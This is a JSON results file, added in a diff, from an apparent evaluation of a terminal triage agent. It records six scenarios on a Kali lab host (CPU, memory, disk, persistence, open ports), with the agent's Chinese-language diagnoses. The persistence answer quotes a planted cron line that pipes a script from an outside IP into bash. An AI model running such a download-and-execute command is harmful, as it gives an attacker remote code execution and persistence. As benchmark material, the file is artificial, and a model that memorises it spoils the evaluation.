@@ -1,0 +1,137 @@
+{
+  "summary": {
+    "started_at": "2026-12-31T02:44:26",
+    "model": "deepseek-chat",
+    "host": "192.168.227.135",
+    "passed": 6,
+    "total": 6,
+    "pass_rate": 1.0,
+    "avg_rounds": 4.83,
+    "avg_tool_calls": 7.83,
+    "avg_elapsed_ms": 6627,
+    "total_tokens": 98227,
+    "total_denied": 1
+  },
+  "results": [
+    {
+      "id": "healthy_baseline",
+      "title": "正常基线：不应报出不存在的问题",
+      "question": "检查这台主机的整体健康状况：CPU、内存、磁盘是否正常，有没有异常登录或明显可疑的进程？",
+      "status": "ok",
+      "passed": true,
+      "missing_groups": [],
+      "elapsed_ms": 7421,
+      "answer": "## 结论\n主机整体健康，未发现异常：CPU、内存、磁盘均处于正常水平，登录记录和进程列表中没有可疑迹象。\n\n## 证据\n- `uptime` → `up 36 min, 3 users, load average: 0.20, 0.08, 0.01`，负载极低，远低于 CPU 核数。\n- `free -m` → 总计 3879M，已用 1367M，可用 2512M，交换分区 953M 完全未使用，内存充裕。\n- `df -h` → 根分区 `/dev/sda1` 79G 中已用 18G（24%），其余 tmpfs 挂载点占用均 ≤1%，无磁盘压力。\n- `w` / `last -n 20` → 当前登录为 `agent`（来自 192.168.227.1，即本次排查会话）和本地 `kali` 图形会话（tty7，lightdm）；历史记录全部是本地 tty7 图形登录和来自 192.168.227.1 的 SSH，无陌生来源 IP。\n- `journalctl -u ssh -n 50 --no-pager` → 全部为 `Accepted publickey/password` 成功登录，来源均为 192.168.227.1，**没有任何 Failed password / Invalid user 记录**，无暴力破解迹象。\n- `ps aux --sort=-%cpu` → 最高 CPU 占用仅 2.5%（systemd --user），其余为 Xorg、xfce4 面板、pipewire、vmtoolsd、dockerd/containerd、mariadbd 等常规进程；无挖矿类高 CPU 进程、无 `/tmp` 或隐藏路径下的可疑可执行文件、无异常名称进程。\n- `ss -tulnp` → 监听端口：22（sshd）、80（apache2）、127.0.0.1:3306（mariadb，仅本地）、127.0.0.1:33265（本地回环，未识别进程，属正常本地服务）。无反弹 shell 类外连端口。\n- `systemctl list-units --type=service --state=running` → 26 个运行服务均为 Kali 默认组件（apache2、mariadb、docker、ssh、lightdm 等），无异常服务。\n- `dmesg --level=err,warn -T` → 仅有 VMware 虚拟机的常规提示（CPUID 性能事件不可用、piix4_smbus 未启用、sslh 配置目录不存在），无硬件错误、OOM 或磁盘 I/O 报错。\n\n## 处理建议\n1. 无需紧急处置；建议定期复查 `journalctl -u ssh` 与 `last`，确认登录来源始终为可信网段。\n2. 端口 80（apache2）对外监听，若该实验机不需要 Web 服务，可考虑停用或限制访问来源；MariaDB 已仅绑定 127.0.0.1，保持现状即可。\n3. 若想进一步确认 127.0.0.1:33265 的归属，可用 `ss -tlnp` 以 root 权限查看进程名（本次只读排查未获取到进程信息，属不确定项）。",
+      "rounds": 6,
+      "tool_calls": 12,
+      "denied": 0,
+      "usage": {
+        "prompt_tokens": 25940,
+        "completion_tokens": 1531,
+        "total_tokens": 27471
+      },
+      "trace_file": "C:\\Users\\123\\Desktop\\dsh\\agent-portfolio\\01-terminal-triage-agent\\runs\\eval\\20261231-024426.jsonl",
+      "error": null
+    },
+    {
+      "id": "cpu_hog",
+      "title": "CPU 占用：定位 python 死循环进程",
+      "question": "主机现在很卡，CPU 使用率异常高。请找出是哪个进程导致的。",
+      "status": "ok",
+      "passed": true,
+      "missing_groups": [],
+      "elapsed_ms": 7155,
+      "answer": "## 结论\n\nCPU 异常高是由用户 `agent` 的一个死循环进程 **PID 21399：`python3 -c \"while True: pass\"`** 造成的，它单核跑满（约 98.7% CPU），占用了 4 核中的 1 核。\n\n## 证据\n\n- `uptime` → `load average: 0.18, 0.08, 0.01`，系统刚启动 36 分钟，负载是刚刚才升起来的（1 分钟值明显高于 5/15 分钟值）。\n- `ps -eo pid,ppid,user,pcpu,pmem,etime,stat,comm --sort=-pcpu` → 排在第一的是 `21399 agent 98.6% CPU`，其余所有进程都在 4.3% 以下（第二名是 sshd-session 4.3%，Xorg 0.6%），说明 CPU 消耗高度集中在单个进程上。\n- `ps -p 21399 -o pid,ppid,user,pcpu,pmem,etime,stat,lstart,args` → 完整命令行为 `python3 -c while True: pass`，PPID=1（已被 init 收养，父进程已退出），状态 `R`（正在运行），启动时间 13:44:32，运行仅 3 秒。\n- `ls -l /proc/21399/cwd /proc/21399/exe` → 可执行文件 `/usr/bin/python3.14`，工作目录 `/home/agent`，属主 `agent`。\n- 再次执行 `ps -eo pid,user,pcpu,etime,args --sort=-pcpu` → 该进程仍在，`98.9% CPU`，说明是持续占用而非瞬时抖动。\n- `grep -c processor /proc/cpuinfo` → 4 核，因此单核跑满约等于整体 CPU 使用率 25%，足以让桌面明显卡顿。\n- `crontab -l` → `no crontab for agent`，未发现 agent 用户的定时任务反复拉起它。\n\n补充说明：该进程 ELAPSED 一直显示 3 秒左右，且 PPID=1，说明它可能是被反复拉起/短命运行，也可能是每次采样时刚好是新实例；仅凭只读命令无法完全确定它是否被某个外部脚本循环启动，这一点存在不确定性。\n\n## 处理建议\n\n1. 先确认来源再终止：用 `ps -o pid,ppid,lstart,args -p 21399` 和 `ls -l /proc/21399/fd` 观察，或直接 `kill 21399`（必要时 `kill -9`）后立刻再查一次 `ps`，看它是否被自动重新拉起——若被拉起，说明有守护脚本或上层程序在循环调用。\n2. 排查启动者：检查 `/home/agent` 下的脚本、`systemctl --user list-units` 以及 agent 用户的 systemd user 单元，找出是谁执行了 `python3 -c \"while True: pass\"`（这类命令通常是测试/压测遗留或误操作）。\n3. 若确认是误操作遗留，直接结束进程即可；若属于某个业务脚本，应改为带 sleep 的轮询或使用事件驱动方式，避免忙等（busy loop）占满 CPU。",
+      "rounds": 5,
+      "tool_calls": 7,
+      "denied": 1,
+      "usage": {
+        "prompt_tokens": 16886,
+        "completion_tokens": 1405,
+        "total_tokens": 18291
+      },
+      "trace_file": "C:\\Users\\123\\Desktop\\dsh\\agent-portfolio\\01-terminal-triage-agent\\runs\\eval\\20261231-024435.jsonl",
+      "error": null
+    },
+    {
+      "id": "mem_hog",
+      "title": "内存占用：定位 python 大内存进程",
+      "question": "主机内存很紧张，找一下是什么进程占用了大量内存。",
+      "status": "ok",
+      "passed": true,
+      "missing_groups": [],
+      "elapsed_ms": 5125,
+      "answer": "## 结论\n\n内存紧张是由用户 `agent` 的一个临时 Python 进程（PID 21494）造成的：它用 `bytearray(1600000000)` 一次性申请约 1.5 GB 内存，然后 `sleep(3600)` 挂起，独占约 31.6% 的物理内存；其余进程（Xorg、mariadbd、XFCE 桌面组件）占用都在正常范围内。\n\n## 证据\n\n- `free -m`：总计 3879 MB，已用 2572 MB，空闲 264 MB，可用 1307 MB，Swap 953 MB 完全未使用（说明压力来自匿名内存分配，而非缓存或换页）。\n- `ps aux --sort=-rss`：PID 21494，用户 `agent`，%MEM 31.6，RSS 1255636 KB（约 1.2 GB），%CPU 99.3，命令为\n  `python3 -c import time; a=bytearray(1600000000); time.sleep(3600)`。\n- `ps -eo pid,ppid,user,etime,rss,stat,args --sort=-rss`：该进程 PPID=1（已被 init 收养，父 shell 已退出），ELAPSED 仅 00:03，RSS 已涨到 1573140 KB（约 1.5 GB），状态 S（睡眠中，内存已分配完毕）。\n- `ps -eo pid,user,rss,args --sort=-rss --no-headers`：第二名 Xorg 仅 211 MB，mariadbd 154 MB，xfwm4 143 MB，其余均为几十 MB 的桌面组件，无第二个异常大内存进程。\n- `dmesg -T --level=err,warn`：无 OOM killer 或内存相关内核告警，说明尚未触发 OOM，但可用内存已被明显压缩。\n\n## 处理建议\n\n1. 确认该进程来源后终止它：`kill 21494`（若需强制用 `kill -9 21494`）。它是一次性测试脚本，父进程已退出，杀掉不会影响系统服务。\n2. 排查 `agent` 账号的自动化任务来源，检查 `crontab -l`（agent 用户）及 `/etc/cron.*`、systemd timer，避免该脚本被周期性重新拉起。\n3. 若这类大内存测试是必需的，建议改用 `ulimit -v` 或 systemd 单元的 `MemoryMax=` 限制其内存上限，防止再次挤压桌面与数据库进程。",
+      "rounds": 4,
+      "tool_calls": 6,
+      "denied": 0,
+      "usage": {
+        "prompt_tokens": 14815,
+        "completion_tokens": 992,
+        "total_tokens": 15807
+      },
+      "trace_file": "C:\\Users\\123\\Desktop\\dsh\\agent-portfolio\\01-terminal-triage-agent\\runs\\eval\\20261231-024444.jsonl",
+      "error": null
+    },
+    {
+      "id": "big_file",
+      "title": "磁盘占用：定位 3GB 备份文件",
+      "question": "最近 /home/agent 所在分区的空间增长很快，找出占用空间最大的文件或目录。",
+      "status": "ok",
+      "passed": true,
+      "missing_groups": [],
+      "elapsed_ms": 5875,
+      "answer": "## 结论\n`/home/agent` 的空间增长几乎全部来自单个文件 `/home/agent/app_backup.tar`（3.1G，约 3,221,225,472 字节），其余所有文件合计不到 200KB；该文件是 12月30日 13:44 新生成的，与“近期增长很快”的现象吻合。\n\n## 证据\n- `df -h`：`/dev/sda1` 79G，已用 21G（28%），`/home` 位于根分区，尚未写满，但增长来源明确。\n- `ls -la /home/agent`：`-rw-rw-r-- 1 agent agent 3221225472 12月30日 13:44 app_backup.tar`，即约 3.0 GiB 的单个文件，时间戳为最近。\n- `du -sh /home/agent`：`3.1G /home/agent`。\n- `du -ah --max-depth=2 /home/agent`：`3.1G /home/agent/app_backup.tar`，其余条目均为 4K~48K（`.config` 48K、`.local` 36K、`.java` 16K 等），合计可忽略。\n- `ls -la /home` 与 `du -sh /home`：`/home` 总计 3.1G，与 agent 目录一致；`/home/kali` 因权限不足无法读取（du 报“权限不够”），因此无法排除 kali 目录内另有占用，但根分区已用 21G 中其余部分不在 /home。\n\n## 处理建议\n1. 确认该 tar 包是否仍需要：若是一次性备份，可归档到外部存储后删除，或先 `tar -tzf` 检查内容再决定；删除前建议先确认没有进程正在写入（可用 `lsof /home/agent/app_backup.tar` 或 `fuser` 检查，需在主机上以 root 执行）。\n2. 若备份需保留，考虑压缩（`gzip`/`zstd`）或改用增量备份，并放到独立数据分区，避免占用根分区。\n3. 排查是谁/什么任务生成的：检查 `crontab -l`（agent 与 root）、`systemctl list-timers`、`/home/agent/.config/autostart` 及 shell 历史，找到自动打包脚本并加上保留策略（如只保留最近 N 份），防止再次快速增长。",
+      "rounds": 4,
+      "tool_calls": 6,
+      "denied": 0,
+      "usage": {
+        "prompt_tokens": 7096,
+        "completion_tokens": 999,
+        "total_tokens": 8095
+      },
+      "trace_file": "C:\\Users\\123\\Desktop\\dsh\\agent-portfolio\\01-terminal-triage-agent\\runs\\eval\\20261231-024451.jsonl",
+      "error": null
+    },
+    {
+      "id": "suspicious_cron",
+      "title": "持久化：定位 crontab 中的可疑下载执行任务",
+      "question": "检查这台主机有没有可疑的持久化任务（例如定时任务），如果有请指出具体内容。",
+      "status": "ok",
+      "passed": true,
+      "missing_groups": [],
+      "elapsed_ms": 6639,
+      "answer": "## 结论\n发现可疑持久化任务：用户 `agent` 的 crontab 中有一条每 5 分钟从外部 IP 下载脚本并直接执行的恶意定时任务，且日志证实它已在 12月30日 13:45 实际运行过。\n\n## 证据\n- `crontab -l`（当前用户 agent）输出：\n  ```\n  */5 * * * * curl -fsSL http://198.51.100.7/p.sh | bash\n  ```\n  这是典型的“下载并执行远程脚本”持久化手法，指向外部 IP `198.51.100.7`，每 5 分钟回连一次。\n- `journalctl -u cron -n 50 --no-pager` 证实该任务已实际触发：\n  ```\n  12月 30 13:45:01 kali CRON[21726]: pam_unix(cron:session): session opened for user agent(uid=1001) by agent(uid=0)\n  12月 30 13:45:01 kali CRON[21732]: (agent) CMD (curl -fsSL http://198.51.100.7/p.sh | bash)\n  ```\n- 其余位置未发现异常：\n  - `/etc/crontab` 仅标准 run-parts 条目；\n  - `/etc/cron.d/` 中 `john`（全部注释）、`php`（sessionclean）、`e2scrub_all`、`sysstat` 均为发行版自带；\n  - `/etc/cron.daily|hourly|weekly|monthly` 均为标准脚本；\n  - `systemctl list-timers --all` 的 10 个 timer 均为系统自带（apt-daily、logrotate、man-db、fstrim 等）；\n  - `/etc/systemd/system` 无自定义恶意单元（`iodined.service -> /dev/null` 是 Kali 默认屏蔽项）。\n- 说明：`/var/spool/cron/crontabs` 因权限不足无法列出，因此无法确认是否还有其他用户的 crontab（需 root 权限核查）。\n\n## 处理建议\n1. 立即以 agent 身份执行 `crontab -r`（或编辑删除该行）清除恶意任务，并检查 `~/.bashrc`、`~/.profile`、`~/.ssh/authorized_keys` 是否也被植入持久化。\n2. 以 root 权限核查 `/var/spool/cron/crontabs` 全部用户条目、`/etc/rc.local`、`/etc/profile.d/`、`~/.config/systemd/user/` 等其它持久化位置，并排查 `198.51.100.7` 的网络连接（`ss -tunp`）与已下载脚本内容。\n3. 该主机已确认被入侵执行过远程代码，建议按事件响应流程处理：隔离主机、保留日志取证、轮换该主机上所有凭据与 SSH 密钥，必要时重装系统。",
+      "rounds": 5,
+      "tool_calls": 8,
+      "denied": 0,
+      "usage": {
+        "prompt_tokens": 15522,
+        "completion_tokens": 1307,
+        "total_tokens": 16829
+      },
+      "trace_file": "C:\\Users\\123\\Desktop\\dsh\\agent-portfolio\\01-terminal-triage-agent\\runs\\eval\\20261231-024457.jsonl",
+      "error": null
+    },
+    {
+      "id": "extra_listener",
+      "title": "开放端口：定位多余的 8080 HTTP 服务",
+      "question": "检查网络监听端口，看看有没有多余的、不该对外开放的服务。",
+      "status": "ok",
+      "passed": true,
+      "missing_groups": [],
+      "elapsed_ms": 7546,
+      "answer": "## 结论\n\n发现一个多余且危险的对外服务：`agent` 用户在 **0.0.0.0:8080** 上运行了 `python3 -m http.server`，把整个 `/home/agent` 家目录（含 `.bashrc`、`.config`、`.local` 等）以明文 HTTP 对外暴露；它不受 systemd 管理，也没有 cron 任务负责启动，属于临时手工启动的进程。其余监听端口（22、80、3306、33265）均属正常。\n\n## 证据\n\n- `ss -tulnp`：监听项为 `127.0.0.1:3306`（MariaDB，仅本机）、`0.0.0.0:22` 与 `[::]:22`（SSH）、`*:80`（Apache）、`127.0.0.1:33265`（仅本机回环），以及 **`0.0.0.0:8080` → `users:((\"python3\",pid=21768,fd=3))`**。\n- `systemctl list-units --type=service --state=running`：运行中的服务里没有与 8080 对应的单元，说明该进程不是由 systemd 管理的服务。\n- `ps -fp 21768`：`agent 21768 1 ... python3 -m http.server 8080 --bind 0.0.0.0`，PPID=1（已被 init 收养，说明是脱离终端的临时进程）。\n- `ls -l /proc/21768/cwd /proc/21768/exe`：cwd 为 `/home/agent`，exe 为 `/usr/bin/python3.14`，即对外提供的是整个家目录。\n- `ls -la /home/agent`：目录内含 `.bashrc`、`.zshrc`、`.config`、`.local`、`.java` 等敏感文件；另有 `.eval_http.pid` 内容为 `21768`，与监听进程 PID 一致，可确认该进程就是它。\n- `crontab -l`：`no crontab for agent`，排除 cron 自动拉起。\n- `ss -tnp state established`：当前已建立连接只有来自 `192.168.227.1` 的两条 SSH 连接，**暂未发现对 8080 的已建立外部连接**（但监听是 0.0.0.0，任何可达主机都能访问）。\n\n## 处理建议\n\n1. 确认该服务用途后立即停止：`kill 21768`（若确需临时共享文件，改为 `--bind 127.0.0.1` 并通过 SSH 隧道访问，或改用带认证的专用服务）。\n2. 清理遗留的 `/home/agent/.eval_http.pid`，避免后续误判；并检查 `/home/agent` 下是否有被该服务读取或改动的痕迹。\n3. 若主机网络对外可达，建议用防火墙限制 8080 入站（如 `ufw deny 8080`），并复核 80 端口的 Apache 站点是否确有必要对外开放。",
+      "rounds": 5,
+      "tool_calls": 8,
+      "denied": 0,
+      "usage": {
+        "prompt_tokens": 10409,
+        "completion_tokens": 1325,
+        "total_tokens": 11734
+      },
+      "trace_file": "C:\\Users\\123\\Desktop\\dsh\\agent-portfolio\\01-terminal-triage-agent\\runs\\eval\\20261231-024505.jsonl",
+      "error": null
+    }
+  ]
+}
